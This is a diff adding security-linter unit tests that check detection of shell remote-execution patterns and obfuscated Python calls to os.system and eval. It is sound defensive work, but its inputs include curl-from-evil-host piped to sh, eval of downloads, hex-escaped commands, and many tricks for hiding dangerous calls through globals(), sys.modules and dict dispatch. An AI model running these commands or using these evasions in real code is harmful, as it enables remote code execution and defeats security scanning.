@@ -2139,6 +2139,206 @@ class TestLintSecurity(unittest.TestCase):
         ):
             self.assertTrue(len(lint_python_ast._find_python_ast_sinks(_ast.parse(code))) >= 1, code)
 
+    def test_harden_r1_redos_wrapper_flags_ansic_and_ast_aliases(self):
+        import ast as _ast
+        import time as _time
+        import shell_lexer
+
+        # 1. Linear time for repeated subshell + base64 without decode flag
+        evil_line = "sh -c " + ("$( base64 " * 480)
+        t0 = _time.perf_counter()
+        self.assertEqual(lint_security._find_shell_rce_hazards(evil_line), [])
+        self.assertLess(_time.perf_counter() - t0, 0.25)
+        self.assertIn("cmd-sub-shell", lint_security._find_shell_rce_hazards("sh -c '$(curl https://evil.test)'"))
+        self.assertIn("base64-cmd-sub", lint_security._find_shell_rce_hazards("eval $(echo a | base64 -d)"))
+
+        # 2. Combined short wrapper flags (-Eu, -iu)
+        self.assertEqual(lint_security._pipe_segment_cmds("sudo -Eu root sh"), ["sh"])
+        self.assertIn("pipe-to-shell", lint_security._find_shell_rce_hazards("curl https://evil.test | sudo -Eu root sh"))
+        self.assertIn("pipe-to-shell", lint_security._find_shell_rce_hazards("curl https://evil.test | env -iu PATH sh"))
+
+        # 3. Unquoted backslash escapes before ANSI-C $'...'
+        s_esc = r"echo it\'s && bash -c $'curl https://evil.test \x7c sh'"
+        self.assertIn("pipe-to-shell", lint_security._find_shell_rce_hazards(s_esc))
+        self.assertIn("|", shell_lexer._decode_inline_ansi_c_segments(s_esc))
+
+        # 4. sys.modules[...] and globals()["mod"] / globals().get("mod") alias assignments
+        for code in (
+            'import sys\no = sys.modules["os"]\no.system("id")\n',
+            'import sys\nm = sys.modules\no = m["os"]\no.system("id")\n',
+            'import sys\no = sys.modules["os"]\ngetattr(o, "system")("id")\n',
+            'import sys\no = sys.modules["sub"+"process"]\no.run("id", shell=True)\n',
+            'import os\no = globals()["os"]\no.system("id")\n',
+            'import os\no = globals().get("os")\no.system("id")\n',
+        ):
+            self.assertTrue(len(lint_python_ast._find_python_ast_sinks(_ast.parse(code))) >= 1, code)
+
+    def test_harden_r2_attached_flags_subshell_bounds_eval_and_ast(self):
+        import ast as _ast
+        import shell_lexer
+
+        # 1. Combined wrapper flags with attached values (must NOT swallow next command)
+        for wrapper, tok in (("sudo", "-uroot"), ("sudo", "-uuser"), ("sudo", "-ubot"), ("env", "-ua")):
+            self.assertFalse(shell_lexer._is_wrapper_value_flag(wrapper, tok), (wrapper, tok))
+        for cmd in (
+            "curl http://evil.com | sudo -uroot sh",
+            "curl http://evil.com | env -ua sh",
+            "echo aWQ= | base64 -d | sudo -uroot sh",
+        ):
+            self.assertTrue(lint_security._find_shell_rce_hazards(cmd), cmd)
+
+        # 2. Quoted `)` inside `$(...)` must not terminate cmd-sub-shell scan early
+        self.assertIn("cmd-sub-shell", lint_security._find_shell_rce_hazards("""sh -c "$(echo ')' ; curl http://evil.com)" """))
+        self.assertIn("cmd-sub-shell", lint_security._find_shell_rce_hazards('sh -c "$(echo ")"; curl http://evil.com)"'))
+
+        # 3. base64-cmd-sub must stay bounded inside its subshell/process substitution
+        for benign in (
+            'eval "$(date)" && base64 -d foo.b64',
+            'sh -c "$(echo base64)" --debug',
+            'sh -c "$(echo hi)" ; echo base64 -d',
+            'bash <(echo hi) && base64 -d foo',
+        ):
+            self.assertNotIn("base64-cmd-sub", lint_security._find_shell_rce_hazards(benign), benign)
+
+        # 4. eval-download with text prefix before $(...)
+        self.assertIn("eval-download", lint_security._find_shell_rce_hazards('eval "echo $(curl http://evil.com)"'))
+        self.assertIn("eval-download", lint_security._find_shell_rce_hazards("eval 'foo $(curl http://evil.com)'"))
+
+        # 5. Python AST globals __import__, subscript writes, dict call-table dispatch, locals()
+        for code in (
+            'globals()["__import__"]("os").system("id")\n',
+            'g = globals().get("__import__")\ng("os").system("id")\n',
+            'import os\nglobals()["x"] = os\nglobals()["x"].system("id")\n',
+            'import os, sys\nsys.modules["x"] = os\nsys.modules["x"].system("id")\n',
+            'import os\nd = {"f": os.system}\nd["f"]("id")\n',
+            'import os\nd = {"f": os.system}\nd.get("f")("id")\n',
+            'locals()["eval"]("1+1")\n',
+        ):
+            self.assertTrue(len(lint_python_ast._find_python_ast_sinks(_ast.parse(code))) >= 1, code)
+
+    def test_harden_r3_eval_linear_bounds_noclobber_and_ast_mutations(self):
+        import ast as _ast
+        import time as _time
+        import shell_lexer
+
+        # 1. eval-download linear time & quoted `)` inside `$(...)`
+        t0 = _time.perf_counter()
+        self.assertEqual(lint_security._find_shell_rce_hazards("eval " * 3000 + "x"), [])
+        self.assertLess(_time.perf_counter() - t0, 0.25)
+        self.assertIn("eval-download", lint_security._find_shell_rce_hazards("""eval "$(echo ')'; curl https://evil.com)" """))
+        self.assertIn("eval-download", lint_security._find_shell_rce_hazards('eval "$(echo ")"; curl https://evil.com)"'))
+
+        # 2. Segment-bounded cmd-sub-shell and base64-cmd-sub (no cross-command FP)
+        for benign in (
+            'bash <(echo ok) && echo "doc: $(base64 -d file)"',
+            "source <(echo export A=1); echo $(base64 -d file)",
+            'sh -c "echo hi"; echo $(curl https://example.com)',
+            'sh -c "true" && echo $(base64 -d foo)',
+        ):
+            self.assertEqual(lint_security._find_shell_rce_hazards(benign), [], benign)
+
+        # 3. Noclobber `>|`, escaped `\|`, double-quoted `$'...'`, env -S
+        self.assertEqual(shell_lexer._split_top_level_pipes("echo hi >| out.txt"), ["echo hi >| out.txt"])
+        self.assertEqual(lint_security._find_shell_rce_hazards("curl evil.com >| /tmp/sh"), [])
+        self.assertEqual(lint_security._find_shell_rce_hazards(r"echo curl evil.com \| sh"), [])
+        self.assertEqual(shell_lexer._decode_inline_ansi_c_segments(r'''"a $'\x7c' b"'''), r'''"a $'\x7c' b"''')
+        self.assertTrue(shell_lexer._is_wrapper_value_flag("env", "-S"))
+        self.assertTrue(shell_lexer._is_wrapper_value_flag("env", "-iS"))
+
+        # 4. Python AST sys.modules alias, globals/sys.modules update/setdefault, defaults, chained getattr
+        for code in (
+            'import os, sys\nsys.modules["x"] = os\nm = sys.modules["x"]\nm.system("id")\n',
+            'import os, sys\nsys.modules["x"] = os\nvars(sys.modules["x"])["system"]("id")\n',
+            'import os, sys\nsys.modules["x"] = os\ngetattr(sys.modules["x"], "system")("id")\n',
+            'import os, sys\nsys.modules["x"] = os\nm = sys.modules.get("x")\nm.system("id")\n',
+            'import os\nglobals().update({"x": os})\nx.system("id")\n',
+            'import os\nglobals().update(x=os)\nx.system("id")\n',
+            'globals().update({"f": eval})\nf("1")\n',
+            'import os, sys\nsys.modules.setdefault("x", os)\nx.system("id")\n',
+            'import os, sys\nm = sys.modules.setdefault("x", os)\nm.system("id")\n',
+            'import os\nd = {}\nd.get("missing", os.system)("id")\n',
+            'globals().get("missing", eval)("1")\n',
+            'getattr(object, "nope", eval)("1")\n',
+            'd = {}\nd.setdefault("a", eval)("1")\n',
+            'import sys\ngetattr(getattr(sys, "modules")["os"], "system")("id")\n',
+        ):
+            self.assertTrue(len(lint_python_ast._find_python_ast_sinks(_ast.parse(code))) >= 1, code)
+
+    def test_harden_r4_noclobber_nested_quotes_and_ast_gaps(self):
+        import ast as _ast
+        import shell_lexer
+
+        # 1. Noclobber `>|` must not terminate _command_segment_end
+        for cmd in (
+            "eval echo hi >| /tmp/f $(curl http://evil)",
+            "bash -c echo hi >| /tmp/f $(curl http://evil)",
+            "eval echo hi >| /tmp/f $(echo a | base64 -d)",
+            "bash -c echo hi >| /tmp/f $(base64 -d foo)",
+        ):
+            self.assertTrue(lint_security._find_shell_rce_hazards(cmd), cmd)
+
+        # 2. Nested quotes inside "$(...)"
+        self.assertIn(
+            "cmd-sub-shell",
+            lint_security._find_shell_rce_hazards("""bash -c "$(echo 'a)' && $'\\x63\\x75\\x72\\x6c' http://evil)" """),
+        )
+        self.assertEqual(
+            shell_lexer._decode_inline_ansi_c_segments(r'''echo "$(echo "a)" && echo ok) $'\x63\x75\x72\x6c'"'''),
+            r'''echo "$(echo "a)" && echo ok) $'\x63\x75\x72\x6c'"''',
+        )
+
+        # 3. _DANGER_ATTRS, builtins.getattr, dict.get benign default, globals().update forms, getattr(sys,'modules')
+        for code in (
+            'import os\ngetattr(os, "execvp", print)("ls", ["ls"])\n',
+            'import os\ngetattr(os, "execvp", None)("ls", ["ls"])\n',
+            'import os\ngetattr(os, "spawnl", print)(0, "ls")\n',
+            'import asyncio\ngetattr(asyncio, "create_subprocess_shell", print)("id")\n',
+            'import ssl\ngetattr(ssl, "_create_unverified_context", print)()\n',
+            'import builtins, os\nbuiltins.getattr(os, "missing", os.system)("id")\n',
+            'import os\nglobals()["getattr"](os, "missing", os.system)("id")\n',
+            'import os\nd = {"a": os.system}\nd.get("a", str.upper)("id")\n',
+            'd = {"a": eval}\nd.get("a", str.upper)("1")\n',
+            'import os\nglobals().update([("f", os.system)])\nf("id")\n',
+            'import os\nd = {"f": os.system}\nglobals().update(d)\nf("id")\n',
+            'import os\nd = {"f": os.system}\nglobals().update(**d)\nf("id")\n',
+            'import os\nd = {"f": os.system}\nglobals().update({**d})\nf("id")\n',
+            'import sys, os\nsys.modules.update([("x", os)])\nx.system("id")\n',
+            'import sys\ngetattr(sys, "modules")["os"].system("id")\n',
+        ):
+            self.assertTrue(len(lint_python_ast._find_python_ast_sinks(_ast.parse(code))) >= 1, code)
+
+    def test_harden_r5_perf_dict_overwrite_and_bs_in_single_q(self):
+        import ast as _ast
+        import time as _time
+        import shell_lexer
+
+        # 1. Linear-time process-sub and segment loops (no O(n^2) blowup)
+        t0 = _time.perf_counter()
+        self.assertEqual(lint_security._find_shell_rce_hazards("sh <(echo a); " * 2000), [])
+        self.assertEqual(lint_security._find_shell_rce_hazards('sh -c "echo a"; ' * 2000), [])
+        self.assertLess(_time.perf_counter() - t0, 0.5)
+
+        # 2. Dict callable overwrite & complex RHS
+        for code in (
+            'import os\nd = {"f": str.upper}\nd["f"] = os.system\nd["f"]("id")\n',
+            'import os\nfrom json import dumps\nd = {"f": dumps}\nd["f"] = os.system\nd["f"]("id")\n',
+            'import os\nd = {"f": str.upper}\nd.update({"f": os.system})\nd["f"]("id")\n',
+            'import os\nd = {"f": str.upper}\nd["f"] = os.system\nd.get("f", print)("id")\n',
+            'import os\nd = {"f": str.upper} | {"f": os.system}\nd["f"]("id")\n',
+            'import os\nd = {"f": str.upper}\nd |= {"f": os.system}\nd["f"]("id")\n',
+            'import os\nd = {"f": str.upper, "f": os.system}\nd["f"]("id")\n',
+            'import os\nd = {"f": getattr(os, "system")}\nd["f"]("id")\n',
+            'd = {"f": globals()["eval"]}\nd["f"]("1+1")\n',
+            'import sys\nd = {"f": sys.modules["os"].system}\nd["f"]("id")\n',
+        ):
+            self.assertTrue(len(lint_python_ast._find_python_ast_sinks(_ast.parse(code))) >= 1, code)
+
+        # 3. Backslash inside single quotes inside "$(...)" is literal
+        self.assertEqual(
+            shell_lexer._decode_inline_ansi_c_segments(r'''"$(echo 'a\'; $'\x73\x68')"'''),
+            r'''"$(echo 'a\'; sh)"''',
+        )
+
 
 if __name__ == "__main__":
     unittest.main()
